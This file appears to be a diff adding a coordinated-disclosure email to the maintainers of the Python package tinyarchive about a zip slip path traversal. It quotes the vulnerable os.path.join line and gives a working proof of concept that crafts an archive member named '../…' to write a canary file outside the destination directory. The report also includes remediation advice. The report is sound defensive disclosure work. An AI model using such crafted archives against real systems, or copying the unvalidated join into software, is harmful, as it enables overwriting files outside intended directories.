@@ -1,0 +1,131 @@
+From: CBS-03-G04 VulnFlow team <vulnflow-team@example.org>
+To: security@tinyarchive.example
+Subject: [SECURITY] Private vulnerability report for tinyarchive
+ (CASE-x_VULNFLOW-2026-6267191d)
+Date: Wed, 25 Nov 2026 09:16:06 +0000
+Content-Type: text/plain; charset="utf-8"
+Content-Transfer-Encoding: quoted-printable
+MIME-Version: 1.0
+
+Hello tinyarchive maintainers,
+
+We found a security issue and are reporting it privately according to your se=
+curity policy.
+We propose a disclosure date 90 days after this report, or earlier if a fix i=
+s released;
+please tell us if you need more time. Details follow.
+
+# Archive extraction path traversal (zip slip) in tinyarchive
+
+| Field | Value |
+|---|---|
+| Advisory id | `x_VULNFLOW-2026-6267191d` |
+| Package | PyPI / `tinyarchive` |
+| Affected versions | introduced 0, fixed 1.1 |
+| Weakness | CWE-22 |
+| CVSS 3.1 | 6.5 (MEDIUM) `CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:N/I:H/A:N` |
+| Status | Private report -- embargoed, please do not publish before the agre=
+ed date |
+
+## Description
+
+Archive member name is joined to a destination directory without checking tha=
+t the result stays inside it (zip slip). A crafted member such as '../../x' e=
+scapes.
+
+Affected code:
+- `tinyarchive/__init__.py:15` (semgrep)
+
+Verified in an isolated sandbox: 3/3 runs reproduced with a harmless canary.
+
+## Affected code
+
+- `tinyarchive/__init__.py:15` -- Archive extraction path traversal (zip slip=
+) (reported by semgrep; rules semgrep:archive-member-path-join)
+
+  ```python
+  target =3D os.path.join(dest_dir, member)          # CWE-22: member name is=
+ not validated
+  ```
+
+## Proof of concept
+
+The proof of concept below uses a harmless canary and was run 3 times in a di=
+sposable container
+without network access (read-only root file system, non-root user, all capabi=
+lities dropped):
+3/3 runs reproduced.
+
+```
+run 1: exit=3D0 VULNFLOW_RESULT reproduced canary written outside dest: /tmp/=
+work/vulnflow_canary_80e951386fabf32f.txt
+run 2: exit=3D0 VULNFLOW_RESULT reproduced canary written outside dest: /tmp/=
+work/vulnflow_canary_4fd7072dc46cdcb6.txt
+run 3: exit=3D0 VULNFLOW_RESULT reproduced canary written outside dest: /tmp/=
+work/vulnflow_canary_3c6019bd2dd29d7f.txt
+```
+
+```python
+"""VulnFlow PoC for finding 6267191dddda3d10 (CWE-22 at tinyarchive/__init__.=
+py:15).
+
+Canary: an archive whose single member is named '../vulnflow_canary_<token>.t=
+xt'.
+Reproduced if extracting into /tmp/work/dest creates the canary file in /tmp/=
+work,
+i.e. outside the destination directory. Nothing else is touched. Runs only in=
+side the
+VulnFlow sandbox (no network, read-only root, in-memory /tmp).
+Assumed signature: extract_all(archive_path, dest_dir) -- edit the call if it=
+ differs.
+"""
+import os
+import secrets
+import sys
+import zipfile
+
+from tinyarchive import extract_all as target
+
+token =3D secrets.token_hex(8)
+work =3D "/tmp/work"
+dest =3D os.path.join(work, "dest")
+os.makedirs(dest, exist_ok=3DTrue)
+archive =3D os.path.join(work, "canary.zip")
+member =3D f"../vulnflow_canary_{token}.txt"
+with zipfile.ZipFile(archive, "w") as z:
+    z.writestr(member, token)
+
+try:
+    target(archive, dest)
+except Exception as exc:  # a fixed version is expected to refuse the member
+    print(f"VULNFLOW_RESULT not_reproduced rejected: {type(exc).__name__}: {e=
+xc}")
+    sys.exit(1)
+
+escaped =3D os.path.join(work, f"vulnflow_canary_{token}.txt")
+if os.path.isfile(escaped) and open(escaped).read() =3D=3D token:
+    print(f"VULNFLOW_RESULT reproduced canary written outside dest: {escaped}=
+")
+    sys.exit(0)
+print("VULNFLOW_RESULT not_reproduced canary stayed inside dest")
+sys.exit(1)
+
+```
+
+## Suggested remediation
+
+- Resolve each member path (`os.path.realpath`) and reject it unless it stays=
+ under the destination (`os.path.commonpath`); for tar use `extractall(filter=
+=3D"data")`.
+
+## Disclosure
+
+We follow coordinated disclosure (ISO/IEC 29147): we propose publishing 90 da=
+ys after this report or when a
+fixed release is available, whichever is first, and we are happy to adjust th=
+e date. We can request a CVE identifier
+or you may do so through your CNA / GitHub Security Advisories.
+
+## References
+
+- https://cwe.mitre.org/data/definitions/22.html
